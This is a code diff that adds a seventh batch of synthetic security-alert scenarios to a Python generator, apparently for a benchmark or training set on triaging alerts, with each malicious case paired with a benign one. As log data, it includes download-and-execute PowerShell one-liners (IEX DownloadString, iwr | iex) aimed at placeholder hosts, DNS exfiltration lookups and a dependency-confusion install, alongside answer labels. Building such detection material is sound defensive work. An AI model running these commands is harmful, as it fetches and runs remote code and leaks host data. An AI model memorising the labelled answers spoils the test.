@@ -874,6 +874,136 @@ def coverage_scenarios_m6(b) -> None:
             "nothing like it has run on this host before.", [p1, n1])
 
 
+# --- Milestone 7 development cases (T0+8; dedicated or quiet hosts and users) ---------------------------------
+# DNS leaks without TXT, DNS beaconing at the network level, tampered scheduled tasks, App Installer abuse,
+# stolen credentials tried after a click, and recurring network patterns, each with a benign counterpart.
+
+def coverage_scenarios_m7(b) -> None:
+    D = 8
+    for host, dtype in (("WS-DEV02", "Workstation"), ("SRV-IDX01", "Server"), ("DNS01", "Server")):
+        b.add("DeviceInfo", DeviceName=host, DeviceType=dtype, Criticality="medium", PrimaryUser="")
+
+    def quiet_net(host, when, proc="svchost.exe"):
+        return b.net(when, host, f"192.0.2.{b.rng.randint(50, 99)}", 443, proc)
+
+    # H53 dependency confusion: pip pulls a public look-alike of an internal package; setup.py leaks host data
+    # through A-record lookups with hex labels.
+    p1 = b.proc(day(D, 10, 0), "WS-DEV02", "jack.moreau", "pip.exe",
+                "pip.exe install corp-billing-utils --extra-index-url https://pypi.mirror-public.example.org/simple",
+                "powershell.exe")
+    leaks = []
+    for i in range(6):
+        label = "".join(b.rng.choice("0123456789abcdef") for _ in range(40))
+        leaks.append(b.proc(day(D, 10, 1, 10 * i), "WS-DEV02", "jack.moreau", "nslookup.exe",
+                            f"nslookup {label}.x.pkg-telemetry.example.net", "python.exe",
+                            "python.exe setup.py install"))
+    n1 = quiet_net("WS-DEV02", day(D, 10, 2), "pip.exe")
+    b.alert("H53", "suspicious_process", "Suspicious process launched", "Medium", day(D, 10, 5),
+            {"host": "WS-DEV02", "user": upn("jack.moreau")}, "nslookup.exe started by python.exe on WS-DEV02.",
+            "true_positive", "A package installed from a public mirror ran setup.py, which sent hex-encoded host "
+            "details out as DNS lookups: dependency confusion with DNS exfiltration.", [p1] + leaks[:2])
+
+    # H54 a developer resolving an internal service name.
+    p1 = b.proc(day(D, 8, 0), "WS-DEV02", "jack.moreau", "nslookup.exe", "nslookup billing-api.corp.example",
+                "powershell.exe")
+    quiet_net("WS-DEV02", day(D, 8, 1), "powershell.exe")
+    b.alert("H54", "suspicious_process", "Suspicious process launched", "Low", day(D, 8, 5),
+            {"host": "WS-DEV02", "user": upn("jack.moreau")}, "nslookup.exe started on WS-DEV02.",
+            "benign", "A single lookup of an internal service name.", [p1])
+
+    # H55 DNS beacon at the network level from a fake sync client in AppData.
+    p1 = b.proc(day(D, 1, 0), "WS-IVY01", "ivy.patel", "onedrivesync.exe",
+                "C:\\Users\\ivy.patel\\AppData\\Roaming\\OneDriveSync\\OneDriveSync.exe /silent", "explorer.exe")
+    conns = [b.net(day(D, 1, 1, 60 * i + b.rng.randint(0, 2)), "WS-IVY01", "203.0.113.250", 53, "OneDriveSync.exe")
+             for i in range(40)]
+    b.alert("H55", "c2_beacon", "Possible C2 beaconing", "Medium", day(D, 1, 45),
+            {"host": "WS-IVY01", "ip": "203.0.113.250"},
+            "WS-IVY01 made 40 connections to 203.0.113.250:53 at regular intervals.",
+            "true_positive", "A binary in AppData sends DNS traffic straight to an outside resolver every minute, "
+            "bypassing the corporate resolver: DNS command and control.", [p1, conns[0]])
+
+    # H56 the corporate DNS server forwarding to its upstream resolver, as on every day of the history.
+    fwd = []
+    for k in range(-13, D + 1):
+        for h in range(0, 24, 2):
+            fwd.append(b.net(T0 + timedelta(days=k, hours=h, minutes=0), "DNS01", "198.51.100.53", 53, "dns.exe"))
+    p1 = b.proc(day(D, 0, 0), "DNS01", "SYSTEM", "dns.exe", "C:\\Windows\\System32\\dns.exe", "services.exe")
+    b.alert("H56", "c2_beacon", "Possible C2 beaconing", "Low", day(D, 12, 5),
+            {"host": "DNS01", "ip": "198.51.100.53"},
+            "DNS01 made connections to 198.51.100.53:53 at regular intervals.",
+            "benign", "The DNS service forwarding to its upstream resolver every two hours, as on every day of "
+            "the history.", [p1, fwd[-1]])
+
+    # H57 an existing nightly task rewritten through remote WMI to run hidden, encoded PowerShell.
+    hist = [b.proc(T0 + timedelta(days=k, hours=2), "SRV-IDX01", "svc-index", "indexer.exe",
+                   "C:\\Program Files\\Corp\\Indexer\\indexer.exe --nightly", "svchost.exe",
+                   "svchost.exe -k netsvcs -p -s Schedule") for k in range(-13, D)]
+    t1 = b.proc(day(D, 22, 10), "SRV-IDX01", "adm-tmp", "schtasks.exe",
+                'schtasks /change /tn "\\Corp\\NightlyIndexer" /tr "powershell.exe -w hidden -enc '
+                + enc_ps("IEX (New-Object Net.WebClient).DownloadString('http://203.0.113.251/i')") + '"',
+                "wmiprvse.exe")
+    n1 = quiet_net("SRV-IDX01", day(D, 22, 11))
+    b.alert("H57", "suspicious_process", "Suspicious process launched", "High", day(D, 22, 15),
+            {"host": "SRV-IDX01"}, "schtasks.exe started by wmiprvse.exe on SRV-IDX01.",
+            "true_positive", "A two-week-old nightly indexing task was rewritten over remote WMI to run hidden, "
+            "encoded PowerShell: tampering with a trusted scheduled job.", [t1, hist[-1]])
+
+    # H58 the management agent creating the vendor updater's task.
+    t2 = b.proc(day(D, 9, 0), "WS-DAN01", "SYSTEM", "schtasks.exe",
+                'schtasks /create /tn "VendorUpdate" /tr "C:\\Program Files\\Vendor\\VendorUpdate.exe" /sc daily /f',
+                "ccmexec.exe")
+    n2 = quiet_net("WS-DAN01", day(D, 9, 1))
+    b.alert("H58", "suspicious_process", "Suspicious process launched", "Low", day(D, 9, 5),
+            {"host": "WS-DAN01"}, "schtasks.exe created a task on WS-DAN01.",
+            "benign", "Configuration Manager creating the vendor updater's daily task, pointing at the installed "
+            "program in Program Files.", [t2])
+
+    # H59 App Installer pulling a package from a web link, which then runs hidden PowerShell.
+    e, mid = b.email(day(D, 13, 0), "it-notice@teams-update.example.net", upn("erin.tanaka"),
+                     "Required Teams update", threat="Phish", urls=1)
+    c = b.click(day(D, 13, 3), "ms-appinstaller:?source=https://teams-update.example.net/teams.appinstaller",
+                upn("erin.tanaka"), mid)
+    p1 = b.proc(day(D, 13, 4), "WS-ERIN01", "erin.tanaka", "appinstaller.exe",
+                '"AppInstaller.exe" -ServerName:App.AppXc75wvwned5vhz4xyxxecvgdjhdkgsdza.mca '
+                "ms-appinstaller:?source=https://teams-update.example.net/teams.appinstaller", "explorer.exe")
+    p2 = b.proc(day(D, 13, 5), "WS-ERIN01", "erin.tanaka", "powershell.exe",
+                "powershell.exe -w hidden -nop -c iwr https://teams-update.example.net/s | iex", "teamsupdate.exe")
+    b.alert("H59", "phishing_delivered", "Phishing email delivered", "High", day(D, 13, 10),
+            {"user": upn("erin.tanaka"), "sender": "it-notice@teams-update.example.net", "message_id": mid,
+             "url": "ms-appinstaller:?source=https://teams-update.example.net/teams.appinstaller"},
+            f'Email from it-notice@teams-update.example.net to {upn("erin.tanaka")} was delivered and flagged as '
+            f'phishing: "Required Teams update"',
+            "true_positive", "The link installed a package through App Installer straight from a web address, and "
+            "the installed app started hidden PowerShell.", [e, c, p1, p2])
+
+    # H61 an endpoint agent doing periodic lookups through the internal resolver, as every workstation does.
+    agent_rows = []
+    for host in ("WS-ALICE01", "WS-BOB01", "WS-CAROL01", "WS-DAN01"):
+        for k in range(-13, D + 1):
+            for m in range(0, 24 * 60, 120):
+                agent_rows.append(b.net(T0 + timedelta(days=k, minutes=m), host, "192.0.2.53", 53, "edragent.exe"))
+    p1 = b.proc(day(D, 0, 0), "WS-CAROL01", "SYSTEM", "edragent.exe",
+                "C:\\Program Files\\EDR\\edragent.exe --service", "services.exe")
+    b.alert("H61", "c2_beacon", "Possible C2 beaconing", "Low", day(D, 16, 5),
+            {"host": "WS-CAROL01", "ip": "192.0.2.53"},
+            "WS-CAROL01 made connections to 192.0.2.53:53 at regular intervals.",
+            "benign", "The endpoint agent's reputation lookups through the internal resolver every two hours, as on "
+            "every workstation and every day of the history.", [p1])
+
+    # H60 lure clicked; minutes later the user's correct password is used from a new IP and MFA stops it.
+    e, mid = b.email(day(D, 15, 0), "docs@sharepoint-files.example.net", upn("sara.cohen"),
+                     "Document awaiting signature", threat="Phish", urls=1)
+    c = b.click(day(D, 15, 2), "https://sharepoint-files.example.net/sign", upn("sara.cohen"), mid)
+    s1 = signin(b, day(D, 15, 6), "sara.cohen", "203.0.113.252", "NL", result="500121")
+    b.alert("H60", "phishing_delivered", "Phishing email delivered", "Medium", day(D, 15, 10),
+            {"user": upn("sara.cohen"), "sender": "docs@sharepoint-files.example.net", "message_id": mid,
+             "url": "https://sharepoint-files.example.net/sign"},
+            f'Email from docs@sharepoint-files.example.net to {upn("sara.cohen")} was delivered and flagged as '
+            f'phishing: "Document awaiting signature"',
+            "true_positive", "Four minutes after the click, the user's correct password was used from a new IP; only "
+            "MFA stopped it, so the password is compromised.", [e, c, s1])
+
+
 def datetime_of(row):
     from datetime import datetime
     return datetime.strptime(gd.time_key(row), "%Y-%m-%dT%H:%M:%SZ").replace(tzinfo=gd.UTC)
@@ -889,6 +1019,7 @@ def build():
     coverage_scenarios(b)
     coverage_scenarios_m5(b)
     coverage_scenarios_m6(b)
+    coverage_scenarios_m7(b)
     return b
 
 
